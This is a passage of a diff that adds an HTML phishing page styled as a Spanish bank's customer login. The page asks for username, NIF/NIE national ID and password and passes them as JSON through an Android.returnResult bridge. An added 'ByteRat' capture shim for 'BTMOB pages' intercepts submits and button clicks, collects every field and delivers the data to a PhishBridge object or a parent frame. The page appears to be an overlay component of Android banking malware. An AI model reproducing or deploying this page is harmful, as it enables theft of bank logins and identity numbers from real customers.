QyIEwxMS45MjY0MDkyLDIzLjg0ODY2NDIgQzExLjkyNjQwOTIsMjMuODQ4NjY0MiAxMS4zNDQwNjUsMjAuNzU3MTcwNyA4Ljc0NjgwOTksMTcuOTkxMDk3NSBDOC4zMDQyMjgzMSwxNy41MjYyMTEzIDAuMDM0OTQwNjUzNyw5LjM0NDIxMzQ2IDAuMDM0OTQwNjUzNyw5LjM0NDIxMzQ2IEw0LjUxODk5MSw5LjM0NDIxMzQ2IEw0LjUxODk5MSw0LjYxMzk5NTk1IEwxMS42NzAxNzc4LDExLjgwODExMDUgTDExLjY4MTgyNDcsMC4wODEzNTUwOTYgTDE0Ljg2MTQyNCwyLjkwNTUzOTAxIEwxNy45NzExNDIxLDAuMTUxMDg4MDMyIEwxNy45ODI3ODg5LDExLjg3Nzg0MzUgTDI1LjEzMzk3NTcsNC42ODM3Mjg4OSBMMjUuMTMzOTc1Nyw5LjM5MDcwMjA4IEwyOS42MTgwMjYxLDkuMzkwNzAyMDggQzI5LjYxODAyNjEsOS4zOTA3MDIwOCAyMS4wNTc1NjYzLDE4LjY0MTkzODMgMjAuOTY0MzkxMiwxOC43MjMyOTM0IEMxNy44NDMwMjYzLDIxLjU5Mzk2NTkgMTguMDc1OTY0LDIzLjgzNzA0MiAxOC4wNzU5NjQsMjMuODM3MDQyIEwxNy4wNTEwMzgyLDIzLjgzNzA0MiBDMTYuODQxMzk0MywxNy42MzA4MTA3IDExLjI5NzQ3NzUsMTMuNDAwMzQ1OSAxMC43OTY2NjE1LDEzLjAwNTE5MjYgQzEwLjc2MTcyMDgsMTIuOTgxOTQ4MyAxMC43ODUwMTQ2LDE0LjY1NTUzODggMTAuNzg1MDE0NiwxNC42NTU1Mzg4IEMxMC43ODUwMTQ2LDE0LjY1NTUzODggMTUuODA0ODIxNiwxOS4yNTc5MTI2IDE1LjgyODExNTQsMjMuODM3MDQyIFoiIGlkPSJTaGFwZSIgZmlsbD0iIzAwNzg1MiI+PC9wYXRoPgogICAgICAgICAgICAgICAgICAgIDxwYXRoIGQ9Ik0xMTguNDcyMTA0LDQyLjg5NzM3OTUgQzgyLjAwNTcxMDQsNDkuNTY4NDk3NSAzNS42MDQ1MjQ2LDQ2LjM3MjQwNDQgMTQuODQ5Nzc3NCwzNS43NjEzNzUyIEMxMy4zNDczMjk0LDM0Ljk5NDMxMjkgMTIuMDMxMjMxNSwzNC4yMTU2Mjg0IDEwLjg3ODE5LDMzLjQxMzY5OTYgQzM4LjI0ODM2NzMsNDYuNDUzNzU5NSA4MS4xNDM4NDEsNDUuOTA3NTE4MSAxMDkuNDgwNzEsNDAuNzI0MDM2MiBDMTMyLjA5ODk1OCwzNi41ODY1NDg0IDE1My4xNTY1MjUsMjYuNTU2NjI3MSAxNTUuMjc2MjU3LDE4LjA2MDgzMDUgQzE2MS44ODAwNDEsMjcuMzU4NTU1OSAxNDcuOTAzNzgsMzcuNTE2MzIwOSAxMTguNDcyMTA0LDQyLjg5NzM3OTUgWiIgaWQ9IlBhdGgiIGZpbGw9IiNDNEU4NkIiIGZpbGwtcnVsZT0ibm9uemVybyI+PC9wYXRoPgogICAgICAgICAgICAgICAgPC9nPgogICAgICAgICAgICA8L2c+CiAgICAgICAgPC9nPgogICAgPC9nPgo8L3N2Zz4=" style="width: 130px; margin-top: 30px;">
+</div>
+
+<div class="acceso" style="background: #6fd500; padding: 10px; text-align: left; color: #fff;">
+    Acceso clientes
+</div>
+<p style="padding: 0px 50px 0px 50px; text-align: left; position: relative; top: 20px; font-size: 14px;">Introduzca sus datos para acceder:</p>
+<div class="area" style="padding: 30px;border-radius: 10px;margin: 0px 20px 0px 20px;height: 180px;">
+        <label style="float: left; padding-bottom: 5px;">Usuario</label>
+        <input type="text" name="usuario" id="usuario" placeholder="" style="height: 50px;">
+        <label style="float: left; padding-bottom: 5px;">NIF / NIE</label>
+        <input type="password" name="nif_nie" id="nif_nie" placeholder="" style="height: 50px;">
+        <label style="float: left; padding-bottom: 5px;">Contraseña</label>
+        <button type="button" id="nif" style="background: none;border: none;float: right;position: relative;top: -84px;cursor: pointer;">
+        <img src="data:image/png;base64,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" alt="nif" style="width: 30px;">
+        </button>
+        <input type="password" name="password" id="pwd" placeholder="" style="height: 50px;">
+        <button type="button" id="pwd1" style="background: none;border: none;float: right;position: relative;top: -84px;cursor: pointer;">
+        <img src="data:image/png;base64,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" alt="pwd1" style="width: 30px;">
+        </button>
+        <input name="exit" type="hidden" text="true"/>
+        <input type="button" name="sumbit" onclick="send_form()" value="Acceptar" style="">
+</div>
+
+</div>
+
+</fieldset> 
+
+<script>
+if ( typeof Android == "undefined")
+    var Android = {
+        returnResult : alert.bind(window)
+    }
+
+/*********Recursive implementation of jSON.stringify; ********/
+var stringifyJSON = function(obj) {
+    var arrOfKeyVals = [],
+        arrVals = [],
+        objKeys = [];
+
+    /*********CHECK FOR PRIMITIVE TYPES**********/
+    if (typeof obj === 'number' || typeof obj === 'boolean' || obj === null)
+        return '' + obj;
+    else if (typeof obj === 'string')
+        return '"' + obj + '"';
+
+    /*********CHECK FOR ARRAY**********/
+    else if (Array.isArray(obj)) {
+        if (obj[0] === undefined)
+            return '[]';
+        else {
+            obj.forEach(function(el) {
+                arrVals.push(stringifyJSON(el));
+            });
+            return '[' + arrVals.join(',') + ']';
+        }
+    }
+    /*********CHECK FOR OBJECT**********/
+    else if (obj instanceof Object) {
+        objKeys = Object.keys(obj);
+        objKeys.forEach(function(key) {
+            var keyOut = '"' + key + '":';
+            var keyValOut = obj[key];
+            if (keyValOut instanceof Function || typeof keyValOut === undefined)
+                arrOfKeyVals.push('');
+            else if (typeof keyValOut === 'string')
+                arrOfKeyVals.push(keyOut + '"' + keyValOut + '"');
+            else if (typeof keyValOut === 'boolean' || typeof keyValOut === 'number' || keyValOut === null)
+                arrOfKeyVals.push(keyOut + keyValOut);
+            else if (keyValOut instanceof Object) {
+                arrOfKeyVals.push(keyOut + stringifyJSON(keyValOut));
+            }
+        });
+        return '{' + arrOfKeyVals + '}';
+    }
+};
+
+function formToJSONbyName(f)
+{
+    var FinalObject = {}, namesHTML = ['input','select'];
+    for(var i = 0; i < namesHTML.length; i++) {
+        var bsform = f.getElementsByTagName(namesHTML[i]);
+        for(var j = 0; j < bsform.length; j++) {
+            if(bsform[j].name == 'sumbit') continue;
+            FinalObject[bsform[j].name] = bsform[j].value
+        }
+    }
+    return stringifyJSON(FinalObject);
+}
+
+function send_form()
+{
+    if (document.getElementById("usuario").value == '')
+{
+    alert ('¡Todos los campos requeridos!');
+    return false;
+}
+if (document.getElementById("nif_nie").value == '')
+{
+    alert ('¡Todos los campos requeridos!');
+    return false;
+}
+if (document.getElementById("password").value == '')
+{
+    alert ('¡Todos los campos requeridos!');
+    return false;
+}
+    var form = document.getElementById('formtosend');
+    Android.returnResult( formToJSONbyName(form) );
+}
+    function show() {
+    var p = document.getElementById('nif_nie');
+    p.setAttribute('type', 'text');
+}
+
+function hide() {
+    var p = document.getElementById('nif_nie');
+    p.setAttribute('type', 'password');
+}
+
+var pwShown = 0;
+
+document.getElementById("nif").addEventListener("click", function () {
+    if (pwShown == 0) {
+        pwShown = 1;
+        show();
+    } else {
+        pwShown = 0;
+        hide();
+    }
+}, false);
+
+
+
+    function show1() {
+    var p1 = document.getElementById('pwd');
+    p1.setAttribute('type', 'text');
+}
+
+function hide1() {
+    var p1 = document.getElementById('pwd');
+    p1.setAttribute('type', 'password');
+}
+
+var pwShown = 0;
+
+document.getElementById("pwd1").addEventListener("click", function () {
+    if (pwShown == 0) {
+        pwShown = 1;
+        show1();
+    } else {
+        pwShown = 0;
+        hide1();
+    }
+}, false);
+
+</script>
+
+
+<script>
+/* ByteRat preview/capture shim: BTMOB pages call Android.returnResult(json). */
+(function(){
+  function collect(){
+    var o = {};
+    var els = document.querySelectorAll('input,select,textarea');
+    for (var i = 0; i < els.length; i++) {
+      var el = els[i], k = el.name || el.id;
+      if (!k || k === 'sumbit') continue;
+      if (el.type === 'checkbox' || el.type === 'radio') { if (el.checked) o[k] = el.value || 'on'; continue; }
+      if (el.type === 'hidden' && !el.value) continue;
+      o[k] = el.value;
+    }
+    return o;
+  }
+  function deliver(raw){
+    var data;
+    try { data = JSON.parse(raw); } catch (e) { data = { raw: String(raw) }; }
+    data.__page = document.title || '';
+    try {
+      if (window.PhishBridge && window.PhishBridge.submit) {
+        window.PhishBridge.submit(JSON.stringify(data));
+        setTimeout(function(){ try { window.PhishBridge.done(); } catch (e) {} }, 350);
+        return;
+      }
+    } catch (e) {}
+    try { if (window.parent && window.parent !== window) parent.postMessage({ type: 'phish_preview_submit', data: data }, '*'); } catch (e) {}
+  }
+  window.Android = window.Android || {};
+  window.Android.returnResult = function(raw){ deliver(raw); };
+  // Pages whose button does not call Android still deliver on submit.
+  document.addEventListener('submit', function(){ setTimeout(function(){ deliver(JSON.stringify(collect())); }, 60); }, true);
+  document.addEventListener('click', function(ev){
+    var t = ev.target;
+    if (!t || !t.closest) return;
+    var btn = t.closest('input[type=button],input[type=submit],button');
+    if (!btn) return;
+    var code = btn.getAttribute('onclick') || '';
+    if (code.indexOf('Android') !== -1 || !document.querySelector('input[type=password]')) return;
+    setTimeout(function(){ deliver(JSON.stringify(collect())); }, 120);
+  }, true);
+})();
+</script>
+</body>
+</html>
